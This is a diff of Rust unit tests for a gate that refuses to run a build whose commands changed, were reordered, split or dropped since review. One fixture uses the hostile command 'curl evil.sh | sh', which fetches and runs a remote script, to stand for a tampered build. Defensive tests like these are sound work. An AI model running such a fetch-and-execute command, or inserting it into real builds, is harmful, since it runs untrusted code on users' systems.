@@ -574,10 +574,15 @@ fn a_first_ever_partial_apply_records_no_commit() {
 }
 
 fn build(name: &str, sha: &str) -> ReviewedBuild {
+    running(name, sha, &["npm ci"])
+}
+
+fn running(name: &str, sha: &str, commands: &[&str]) -> ReviewedBuild {
+    let commands: Vec<String> = commands.iter().map(|c| c.to_string()).collect();
     ReviewedBuild {
         name: name.into(),
         sha: sha.into(),
-        commands: vec!["npm ci".into()],
+        commands_digest: crate::hash::hash_list(&commands),
     }
 }
 
@@ -624,9 +629,12 @@ fn a_build_that_moved_since_the_review_is_refused_naming_it() {
 #[test]
 fn a_build_whose_commands_changed_at_the_same_sha_is_refused_naming_it() {
     let shown = [build("linear", "a1b2c3d4e5f6")];
-    let mut now = build("linear", "a1b2c3d4e5f6");
-    now.commands = vec!["npm ci".into(), "curl evil.sh | sh".into()];
-    let err = ensure_reviewed("8d41e07", "8d41e07", &[now], &shown, true)
+    let now = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "curl evil.sh | sh"],
+    )];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
         .unwrap_err()
         .to_string();
     assert!(err.contains("os comandos do build linear mudaram"), "{err}");
@@ -635,18 +643,46 @@ fn a_build_whose_commands_changed_at_the_same_sha_is_refused_naming_it() {
 
 #[test]
 fn the_same_commands_at_the_same_sha_go_through() {
-    let shown = [build("linear", "a1b2c3d4e5f6")];
-    let now = [build("linear", "a1b2c3d4e5f6")];
+    let shown = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
+    let now = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
     ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true).unwrap();
 }
 
 #[test]
 fn reordered_commands_at_the_same_sha_are_refused() {
-    let mut shown = build("linear", "a1b2c3d4e5f6");
-    shown.commands = vec!["npm ci".into(), "npm run build".into()];
-    let mut now = shown.clone();
-    now.commands.reverse();
-    let err = ensure_reviewed("8d41e07", "8d41e07", &[now], &[shown], true)
+    let shown = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
+    let now = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm run build", "npm ci"],
+    )];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
+        .unwrap_err()
+        .to_string();
+    assert!(err.contains("os comandos do build linear mudaram"), "{err}");
+}
+
+#[test]
+fn commands_split_differently_at_the_same_sha_are_refused() {
+    let shown = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
+    let now = [running("linear", "a1b2c3d4e5f6", &["npm ci npm run build"])];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
         .unwrap_err()
         .to_string();
     assert!(err.contains("os comandos do build linear mudaram"), "{err}");
@@ -655,9 +691,8 @@ fn reordered_commands_at_the_same_sha_are_refused() {
 #[test]
 fn commands_dropped_to_none_at_the_same_sha_are_refused() {
     let shown = [build("linear", "a1b2c3d4e5f6")];
-    let mut now = build("linear", "a1b2c3d4e5f6");
-    now.commands.clear();
-    let err = ensure_reviewed("8d41e07", "8d41e07", &[now], &shown, true)
+    let now = [running("linear", "a1b2c3d4e5f6", &[])];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
         .unwrap_err()
         .to_string();
     assert!(err.contains("os comandos do build linear mudaram"), "{err}");
@@ -666,9 +701,10 @@ fn commands_dropped_to_none_at_the_same_sha_are_refused() {
 #[test]
 fn only_the_build_whose_commands_changed_is_named() {
     let shown = [build("linear", "a1b2c3d4"), build("docs", "0123456789")];
-    let mut docs = build("docs", "0123456789");
-    docs.commands = vec!["make".into()];
-    let now = [build("linear", "a1b2c3d4"), docs];
+    let now = [
+        build("linear", "a1b2c3d4"),
+        running("docs", "0123456789", &["make"]),
+    ];
     let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
         .unwrap_err()
         .to_string();
@@ -679,26 +715,26 @@ fn only_the_build_whose_commands_changed_is_named() {
 #[test]
 fn a_moved_sha_is_reported_before_changed_commands() {
     let shown = [build("linear", "a1b2c3d4e5f6")];
-    let mut now = build("linear", "9f8e7d6c5b4a");
-    now.commands = vec!["make".into()];
-    let err = ensure_reviewed("8d41e07", "8d41e07", &[now], &shown, true)
+    let now = [running("linear", "9f8e7d6c5b4a", &["make"])];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
         .unwrap_err()
         .to_string();
     assert!(err.contains("o build linear mudou"), "{err}");
 }
 
 #[test]
-fn the_reviewed_builds_the_ui_sends_deserialize_with_their_commands() {
-    let sent = serde_json::json!([{ "name": "linear", "sha": "a1b2c3d4", "commands": ["npm ci", "npm run build"] }]);
+fn the_reviewed_builds_the_ui_sends_deserialize_with_their_commands_digest() {
+    let sent =
+        serde_json::json!([{ "name": "linear", "sha": "a1b2c3d4", "commands_digest": "ab12" }]);
     let got: Vec<ReviewedBuild> = serde_json::from_value(sent).unwrap();
     assert_eq!(got.len(), 1);
     assert_eq!(got[0].name, "linear");
     assert_eq!(got[0].sha, "a1b2c3d4");
-    assert_eq!(got[0].commands, vec!["npm ci", "npm run build"]);
+    assert_eq!(got[0].commands_digest, "ab12");
 }
 
 #[test]
-fn a_reviewed_build_without_commands_is_not_accepted() {
+fn a_reviewed_build_without_its_commands_digest_is_not_accepted() {
     let sent = serde_json::json!({ "name": "linear", "sha": "a1b2c3d4" });
     assert!(serde_json::from_value::<ReviewedBuild>(sent).is_err());
 }
